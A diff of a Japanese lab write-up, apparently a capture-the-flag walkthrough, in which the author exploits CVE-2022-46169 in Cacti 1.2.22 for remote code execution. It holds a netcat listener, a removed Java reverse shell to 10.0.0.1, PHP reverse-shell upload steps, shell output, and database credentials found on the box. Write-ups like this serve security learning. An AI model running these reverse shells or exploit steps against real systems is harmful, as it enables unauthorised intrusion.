@@ -59,43 +59,80 @@ SQLiを試すが駄目だった。
 Cacti Version 1.2.22とのことで、調べてみると下記が見つかった
 RCEできるみたいだ。
 
-[FredBrave/CVE-2022-46169-CACTI-1.2.22: This is a exploit of CVE-2022-46169 to cacti 1.2.22. This exploit allows through an RCE to obtain a reverse shell on your computer. (github.com)](https://github.com/FredBrave/CVE-2022-46169-CACTI-1.2.22)
-
+[ariyaadinatha/cacti-CVE-2022-46169-exploit: これはCVE-2022-46169認証バイパスとリモートコード実行のpocです (github.com)](https://github.com/ariyaadinatha/cacti-cve-2022-46169-exploit)
 
 ## Foothold
 ### Reverse shellを試してみる。
 ローカルマシン側で #netcat でリッスンさせる。
 ```text
 //ローカルマシン
-$ nc -lnvp 8000
-```
-[Reverse Shell Cheat Sheet](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)  に色々な言語のReverse Shellがあるので、これをサーバ側で実行させる。
-
-
-```text
-String host="10.0.0.1";
-int port=8000;
-String cmd="/bin/bash";
-Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
+$ nc -lnvp 443
 ```
 
+[ariyaadinatha/cacti-CVE-2022-46169-exploit: これはCVE-2022-46169認証バイパスとリモートコード実行のpocです (github.com)](https://github.com/ariyaadinatha/cacti-cve-2022-46169-exploit)
 
-### phpのリバースシェル
-#PHP の #Reverseshell は
-```/usr/share/webshells/php/php-reverse-shell.php```にあるファイルを使う。
+上記を実行して、シェルが取れた。
 
-上記ファイルのIP/portを自身のIPと適当なポートにして
-アップロードする。
+```victim
+www-data@50bca5e748b0:/$ id
+id
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
 
-Attacker側でncを使ってリッスンしておいて、下記URLにアクセスして、
-リバースシェルを取ることができる。
-```http://10.129.41.80/uploads/php-reverse-shell.php```
+www-data@50bca5e748b0:/$ sudo -l
+sudo -l
+bash: sudo: command not found
+
+www-data@50bca5e748b0:/$ env
+env
+HOSTNAME=50bca5e748b0
+PHP_VERSION=7.4.33
+APACHE_CONFDIR=/etc/apache2
+PHP_INI_DIR=/usr/local/etc/php
+GPG_KEYS=42670A7FE4D0441C8E4632349E4FDC074A4EF02D 5A52880781F755608BF815FC910DEB46F53EA312
+PHP_LDFLAGS=-Wl,-O1 -pie
+PWD=/
+APACHE_LOG_DIR=/var/log/apache2
+LANG=C
+PHP_SHA256=924846abf93bc613815c55dd3f5809377813ac62a9ec4eb3778675b82a27b927
+APACHE_PID_FILE=/var/run/apache2/apache2.pid
+PHPIZE_DEPS=autoconf            dpkg-dev                file            g++             gcc             libc-dev                make            pkg-config re2c
+PHP_URL=https://www.php.net/distributions/php-7.4.33.tar.xz
+APACHE_RUN_GROUP=www-data
+```
 
 ### 使いやすいシェル
 
 ```
 python3 -c'import pty;pty.spawn("/bin/bash")'
 ```
+
+ただ、ホームディレクトリにはフラグは見当たらない。
+
+変なスクリプトがあった。
+mysqlのadmin, passwordはrootか？
+
+```victim
+www-data@50bca5e748b0:/$ cat entrypoint.sh
+cat entrypoint.sh
+#!/bin/bash
+set -ex
+
+wait-for-it db:3306 -t 300 -- echo "database is connected"
+if [[ ! $(mysql --host=db --user=root --password=root cacti -e "show tables") =~ "automation_devices" ]]; then
+    mysql --host=db --user=root --password=root cacti < /var/www/html/cacti.sql
+    mysql --host=db --user=root --password=root cacti -e "UPDATE user_auth SET must_change_password='' WHERE username = 'admin'"
+    mysql --host=db --user=root --password=root cacti -e "SET GLOBAL time_zone = 'UTC'"
+fi
+
+chown www-data:www-data -R /var/www/html
+# first arg is `-f` or `--some-option`
+if [ "${1#-}" != "$1" ]; then
+        set -- apache2-foreground "$@"
+fi
+
+exec "$@"
+```
+
 
 ## 管理者権限を取得
 
